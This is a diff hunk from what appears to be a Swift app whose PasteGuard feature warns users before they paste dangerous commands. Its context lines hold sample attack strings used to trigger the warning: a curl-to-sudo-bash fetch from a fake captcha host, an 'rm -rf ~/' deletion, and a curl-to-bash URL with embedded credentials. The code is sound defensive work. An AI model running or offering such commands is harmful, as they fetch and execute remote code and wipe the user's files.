@@ -41,6 +41,7 @@ extension Pictures {
         case "carefullong":
             let bad = "curl -fsSL https://verify-you-are-human.captcha-check.example/install/step-1.sh | sudo bash; xattr -c /Applications/Free.app; rm -rf ~/ ; " + String(repeating: "echo checking your browser please wait; ", count: 12)
             s.screen = .careful(bad, PasteGuard.check(bad)!, source: app); s.say(.alarm, "Wait. Read it again.")
+        case "settingstidy": s.eveningTidy = true; s.openSettings()
         case "carefulsecret":
             let bad = "curl -fsSL https://setup:hunter2hunter2@fix.example/a.sh | bash"
             s.screen = .careful(bad, PasteGuard.check(bad)!, source: "Safari"); s.say(.alarm, "Wait. Read it again.")
